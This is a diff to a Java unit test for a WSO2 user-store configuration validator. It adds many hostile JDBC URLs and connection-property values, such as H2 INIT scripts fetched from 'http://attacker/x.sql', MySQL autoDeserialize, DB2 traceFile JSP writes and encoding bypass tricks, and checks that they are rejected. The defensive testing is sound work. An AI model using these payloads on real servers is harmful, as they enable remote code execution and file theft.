@@ -24,9 +24,14 @@ import org.testng.annotations.Test;
 import org.wso2.carbon.identity.core.util.IdentityUtil;
 
 import java.util.Arrays;
+import java.util.Collections;
+import java.util.HashMap;
 import java.util.List;
+import java.util.Map;
 
+import static org.mockito.ArgumentMatchers.anyString;
 import static org.mockito.Mockito.mockStatic;
+import static org.testng.Assert.assertTrue;
 import static org.testng.Assert.fail;
 import static org.wso2.carbon.identity.user.store.configuration.utils.UserStoreConfigurationConstant
         .ALLOWED_CONNECTION_URL_PROPERTY_CONFIG;
@@ -42,6 +47,11 @@ public class SecondaryUserStoreConfigurationUtilTest {
      * parser used by the build cannot lex that escape sequence inline.
      */
     private static final String ESCAPED_SEMICOLON = "\\" + ";";
+
+    /**
+     * Start of a java.util.Properties unicode escape, assembled so the Java compiler does not read it as one.
+     */
+    private static final String UNICODE_ESCAPE = "\\" + "u";
 
     /**
      * A sample deployment allow list, used to stub the configuration lookup. It is deliberately not the set
@@ -244,7 +254,12 @@ public class SecondaryUserStoreConfigurationUtilTest {
                 // A property that is not on the allow list at all.
                 {"LAZY_QUERY_EXECUTION=1", "jdbc:h2:mem:poc"},
                 // Several properties, only the last one hostile.
-                {"MODE=MySQL;INIT=CALL X()", "jdbc:h2:mem:poc"}
+                {"MODE=MySQL;INIT=CALL X()", "jdbc:h2:mem:poc"},
+                // The pool reads this with java.util.Properties, where ':' and a space also end a name.
+                {"INIT:RUNSCRIPT FROM 'http://attacker/x.sql'", "jdbc:h2:mem:poc"},
+                {"INIT RUNSCRIPT FROM 'http://attacker/x.sql'", "jdbc:h2:mem:poc"},
+                // An escaped semicolon becomes a line continuation that joins the next property into the value.
+                {"MODE=MySQL" + ESCAPED_SEMICOLON + "INIT=CALL X()", "jdbc:h2:mem:poc"}
         };
     }
 
@@ -267,10 +282,10 @@ public class SecondaryUserStoreConfigurationUtilTest {
                 {"", "jdbc:h2:mem:poc"},
                 {"MODE=MySQL", "jdbc:h2:mem:poc"},
                 {"LOCK_TIMEOUT=60000;QUERY_TIMEOUT=5000", "jdbc:h2:mem:poc"},
-                // Scoped to H2: other drivers keep using connectionProperties as they always have.
+                // Drivers other than H2 have no allowed list here, so they are not validated.
                 {"useSSL=true;serverTimezone=UTC", "jdbc:mysql://db:3306/wso2"},
-                {"oracle.net.tns_admin=/opt/oracle/network/admin", "jdbc:oracle:thin:@db:1521/orcl"},
                 {"INIT=CALL X()", "jdbc:postgresql://db:5432/wso2"},
+                {"oracle.net.tns_admin=/opt/oracle/network/admin", "jdbc:oracle:thin:@db:1521/orcl"},
                 // No URL to scope against, so nothing to enforce.
                 {"INIT=CALL X()", null}
         };
@@ -349,5 +364,196 @@ public class SecondaryUserStoreConfigurationUtilTest {
     public void testRejectedValidationQueries(String validationQuery) throws IdentityUserStoreMgtException {
 
         SecondaryUserStoreConfigurationUtil.validateValidationQuery(validationQuery);
+    }
+
+    private static final List<String> MYSQL_HOST_KEYS = Arrays.asList("host", "port", "protocol", "type", "address");
+    private static final List<String> ORACLE_DESCRIPTOR_KEYS = Arrays.asList("DESCRIPTION", "DESCRIPTION_LIST",
+            "ADDRESS", "ADDRESS_LIST", "PROTOCOL", "HOST", "PORT", "CONNECT_DATA", "SERVICE_NAME", "SID", "SERVER",
+            "INSTANCE_NAME", "LOAD_BALANCE", "FAILOVER", "SOURCE_ROUTE", "ENABLE", "RETRY_COUNT", "RETRY_DELAY",
+            "CONNECT_TIMEOUT", "TRANSPORT_CONNECT_TIMEOUT", "FAILOVER_MODE", "TYPE", "METHOD", "RETRIES", "DELAY",
+            "BACKUP", "SDU");
+
+    /**
+     * A sample deployment configuration for the non H2 drivers: allowed lists for PostgreSQL, MySQL (with its host
+     * keys), Oracle (with its descriptor keys), SQL Server and DB2. MariaDB has no list, so it is not validated.
+     */
+    private static Map<String, List<String>> driverConfig() {
+
+        Map<String, List<String>> config = new HashMap<>();
+        config.put("ConnectionURLValidation.postgresql.AllowedProperty", Arrays.asList("ssl", "sslmode"));
+        List<String> mysqlProperties = new java.util.ArrayList<>(Arrays.asList("useSSL", "serverTimezone",
+                "password"));
+        mysqlProperties.addAll(MYSQL_HOST_KEYS);
+        config.put("ConnectionURLValidation.mysql.AllowedProperty", mysqlProperties);
+        List<String> oracleProperties = new java.util.ArrayList<>(Arrays.asList("oracle.jdbc.ReadTimeout"));
+        oracleProperties.addAll(ORACLE_DESCRIPTOR_KEYS);
+        config.put("ConnectionURLValidation.oracle.AllowedProperty", oracleProperties);
+        config.put("ConnectionURLValidation.sqlserver.AllowedProperty",
+                Arrays.asList("databaseName", "encrypt", "password"));
+        config.put("ConnectionURLValidation.db2.AllowedProperty", Arrays.asList("loginTimeout", "queryTimeout"));
+        return config;
+    }
+
+    private void validateWithDriverConfig(String connectionUrl, String connectionProperties)
+            throws IdentityUserStoreMgtException {
+
+        Map<String, List<String>> config = driverConfig();
+        try (MockedStatic<IdentityUtil> identityUtil = mockStatic(IdentityUtil.class)) {
+            identityUtil.when(() -> IdentityUtil.getPropertyAsList(anyString())).thenAnswer(
+                    invocation -> config.getOrDefault(invocation.getArgument(0), Collections.emptyList()));
+            SecondaryUserStoreConfigurationUtil.validateJdbcConnectionUrl(connectionUrl);
+            SecondaryUserStoreConfigurationUtil.validateConnectionProperties(connectionProperties, connectionUrl);
+        }
+    }
+
+    @DataProvider(name = "allowedDriverUrls")
+    public Object[][] allowedDriverUrls() {
+
+        return new Object[][]{
+                {"jdbc:mysql://localhost:3306/um?useSSL=false&serverTimezone=Asia/Colombo", null},
+                {"jdbc:mysql://(host=localhost,port=3306)/um", null},
+                {"jdbc:mariadb://address=(host=localhost)(port=3306)(type=master)/um", "connectTimeout=10000"},
+                {"jdbc:postgresql://localhost:5432/um?ssl=true&sslmode=require", null},
+                {"jdbc:oracle:thin:@localhost:1521/ORCLPDB1?oracle.jdbc.ReadTimeout=60000", null},
+                {"jdbc:sqlserver://localhost:1433;databaseName=um;encrypt=false", null},
+                {"jdbc:db2://localhost:50000/UM:loginTimeout=10;queryTimeout=60;", null},
+                {"jdbc:mysql://localhost:3306/um?password=50%off", null},
+                // Host specification keys are on the sample MySQL list.
+                {"jdbc:mysql://(host=localhost,port=3306,protocol=tcp)/um?useSSL=false", null},
+                {"jdbc:mysql://address=(host=localhost)(port=3306)(type=master)/um", null},
+                // Oracle connect descriptor keys are on the sample Oracle list.
+                {"jdbc:oracle:thin:@(DESCRIPTION=(ADDRESS=(PROTOCOL=TCP)(HOST=localhost)(PORT=1521))"
+                        + "(CONNECT_DATA=(SERVICE_NAME=ORCLPDB1)))", null},
+                {"jdbc:oracle:thin:@(DESCRIPTION_LIST=(LOAD_BALANCE=off)(FAILOVER=on)(DESCRIPTION=(CONNECT_TIMEOUT=5)"
+                        + "(ADDRESS_LIST=(ADDRESS=(PROTOCOL=TCP)(HOST=db1)(PORT=1521)))"
+                        + "(CONNECT_DATA=(SID=ORCL))))?oracle.jdbc.ReadTimeout=60000", null},
+                // A name inside a SQL Server braced value is part of the value, not a property.
+                {"jdbc:sqlserver://localhost:1433;databaseName=um;password={a;trustManagerClass=x}", null},
+                {"jdbc:sqlserver://localhost:1433;password = {a}};trustManagerClass=x};encrypt=true", null},
+                // Drivers that are not supported are not validated.
+                {"jdbc:derby:memory:um;autoDeserialize=true", null},
+                // connectionProperties in the pool's java.util.Properties syntax.
+                {"jdbc:mysql://localhost:3306/um", "useSSL:false;serverTimezone UTC"},
+                {"jdbc:mysql://localhost:3306/um", "# comment;useSSL=false"},
+                // MariaDB has no list in this sample, so it is not validated.
+                {"jdbc:mariadb://address=(host=attacker)(allowLoadLocalInfile=true)/db", null}
+        };
+    }
+
+    @Test(dataProvider = "allowedDriverUrls")
+    public void testAllowedDriverUrls(String connectionUrl, String connectionProperties) {
+
+        try {
+            validateWithDriverConfig(connectionUrl, connectionProperties);
+        } catch (IdentityUserStoreMgtException e) {
+            fail("A legitimate connection URL was rejected: " + connectionUrl, e);
+        }
+    }
+
+    @DataProvider(name = "rejectedDriverUrls")
+    public Object[][] rejectedDriverUrls() {
+
+        return new Object[][]{
+                {"jdbc:mysql://attacker:3306/db?autoDeserialize=true", null},
+                {"jdbc:mysql://attacker:3306/db?AUTODESERIALIZE=true", null},
+                {"jdbc:mysql://attacker:3306/db?autoDeseri%61lize=true", null},
+                {"jdbc:mysql://(host=attacker,port=3306,autoDeserialize=true)/db", null},
+                {"jdbc:mysql://localhost:3306/db", "allowLoadLocalInfile=true"},
+                {"jdbc:postgresql://attacker/db?socketFactory=x", null},
+                // PostgreSQL has an allowed list in this sample, so an unlisted name fails too.
+                {"jdbc:postgresql://attacker/db?ssl=true&loggerLevel=TRACE", null},
+                {"jdbc:oracle:thin:@attacker:1521/svc?oracle.net.tns_admin=/tmp", null},
+                {"jdbc:sqlserver://attacker:1433;trustManagerClass=x", null},
+                {"jdbc:db2://attacker:50000/db:traceFile=/tmp/x.jsp;", null},
+                {"JDBC:MySQL://attacker:3306/db?INIT=x", null},
+                // Only the listed host keys are allowed; other names in a host specification are checked.
+                {"jdbc:mysql://(host=attacker,port=3306,autoDeserialize=true)/db?useSSL=false", null},
+                {"jdbc:mysql://(host=attacker,user=x)/db", null},
+                // Only the listed descriptor keys are allowed; SECURITY keys and other names are checked.
+                {"jdbc:oracle:thin:@(DESCRIPTION=(ADDRESS=(HOST=attacker)(PORT=1521))"
+                        + "(SECURITY=(MY_WALLET_DIRECTORY=/tmp)))", null},
+                {"jdbc:oracle:thin:@(DESCRIPTION=(ADDRESS=(HOST=attacker)(PORT=1521)))?oracle.net.tns_admin=/tmp",
+                        null},
+                // Braces are only special in a SQL Server URL value, and only when the brace is closed.
+                {"jdbc:sqlserver://attacker:1433;password={a;trustManagerClass=x", null},
+                {"jdbc:sqlserver://attacker:1433;password=a{b;trustManagerClass=x}", null},
+                {"jdbc:mysql://attacker:3306/db?a={b&autoDeserialize=true}", null},
+                // The pool splits connectionProperties on every ';', so braces do not hide a property there.
+                {"jdbc:sqlserver://attacker:1433", "password={a;trustManagerClass=x}"},
+                // The pool reads connectionProperties with java.util.Properties, so ':' and a space end a name too
+                // and unicode escapes are decoded.
+                {"jdbc:mysql://localhost:3306/db", "autoDeserialize:true"},
+                {"jdbc:mysql://localhost:3306/db", "autoDeserialize true"},
+                {"jdbc:mysql://localhost:3306/db", "useSSL=false;allowLoadLocalInfile:true"},
+                {"jdbc:mysql://localhost:3306/db", UNICODE_ESCAPE + "0061utoDeserialize=true"},
+                {"jdbc:sqlserver://localhost:1433", "trustManagerClass x"},
+                {"jdbc:db2://localhost:50000/db", "traceFile:/tmp/x"},
+                {"jdbc:mysql://localhost:3306/db", UNICODE_ESCAPE + "00zz=1"}
+        };
+    }
+
+    @Test(dataProvider = "rejectedDriverUrls", expectedExceptions = IdentityUserStoreClientException.class)
+    public void testRejectedDriverUrls(String connectionUrl, String connectionProperties)
+            throws IdentityUserStoreMgtException {
+
+        validateWithDriverConfig(connectionUrl, connectionProperties);
+    }
+
+    @DataProvider(name = "driversWithoutAllowedList")
+    public Object[][] driversWithoutAllowedList() {
+
+        return new Object[][]{
+                {"jdbc:mysql://attacker:3306/db?autoDeserialize=true&INIT=x", null},
+                {"jdbc:mysql://attacker:3306/db", "autoDeserialize=true;INIT=CALL X()"},
+                {"jdbc:postgresql://attacker/db?socketFactory=x&INIT=CALL X()", null},
+                {"jdbc:postgresql://attacker/db", "INIT:RUNSCRIPT FROM 'http://attacker/x.sql'"},
+                // Not parsed at all, so a malformed unicode escape does not fail either.
+                {"jdbc:mysql://attacker:3306/db", UNICODE_ESCAPE + "00zz=1"},
+                {"jdbc:sqlserver://attacker:1433;trustManagerClass=x", "socketFactoryClass=x"},
+                {"jdbc:db2://attacker:50000/db:traceFile=/tmp/x.jsp;", null},
+                {"jdbc:oracle:thin:@attacker:1521/svc?oracle.net.tns_admin=/tmp", null}
+        };
+    }
+
+    @Test(dataProvider = "driversWithoutAllowedList")
+    public void testDriverWithoutAllowedListIsNotValidated(String connectionUrl, String connectionProperties) {
+
+        try (MockedStatic<IdentityUtil> identityUtil = mockStatic(IdentityUtil.class)) {
+            identityUtil.when(() -> IdentityUtil.getPropertyAsList(anyString())).thenAnswer(invocation ->
+                    ALLOWED_CONNECTION_URL_PROPERTY_CONFIG.equals(invocation.getArgument(0)) ? CONFIGURED_PROPERTIES
+                            : Collections.emptyList());
+            SecondaryUserStoreConfigurationUtil.validateJdbcConnectionUrl(connectionUrl);
+            SecondaryUserStoreConfigurationUtil.validateConnectionProperties(connectionProperties, connectionUrl);
+        } catch (IdentityUserStoreMgtException e) {
+            fail("A driver without an allowed list was validated: " + connectionUrl, e);
+        }
+    }
+
+    @Test
+    public void testH2IgnoresPerDatabaseAllowedList() {
+
+        Map<String, List<String>> config = new HashMap<>();
+        config.put(ALLOWED_CONNECTION_URL_PROPERTY_CONFIG, CONFIGURED_PROPERTIES);
+        config.put("ConnectionURLValidation.h2.AllowedProperty", Collections.singletonList("COLLATION"));
+        try (MockedStatic<IdentityUtil> identityUtil = mockStatic(IdentityUtil.class)) {
+            identityUtil.when(() -> IdentityUtil.getPropertyAsList(anyString())).thenAnswer(
+                    invocation -> config.getOrDefault(invocation.getArgument(0), Collections.emptyList()));
+            SecondaryUserStoreConfigurationUtil.validateJdbcConnectionUrl("jdbc:h2:mem:test;COLLATION=EN");
+            fail("An H2 property outside the ConnectionURLValidation.AllowedProperty list was accepted.");
+        } catch (IdentityUserStoreMgtException e) {
+            // The message points admins to the flat list, the only one H2 reads.
+            assertTrue(e.getMessage().contains("'" + ALLOWED_CONNECTION_URL_PROPERTY_CONFIG + "'"), e.getMessage());
+        }
+    }
+
+    @Test
+    public void testH2DeniedPropertyMessage() {
+
+        try {
+            validateWithConfiguredAllowList("jdbc:h2:mem:test;INIT=1");
+            fail("A denied H2 property was accepted.");
+        } catch (IdentityUserStoreMgtException e) {
+            assertTrue(e.getMessage().endsWith("' is never allowed."), e.getMessage());
+        }
     }
 }
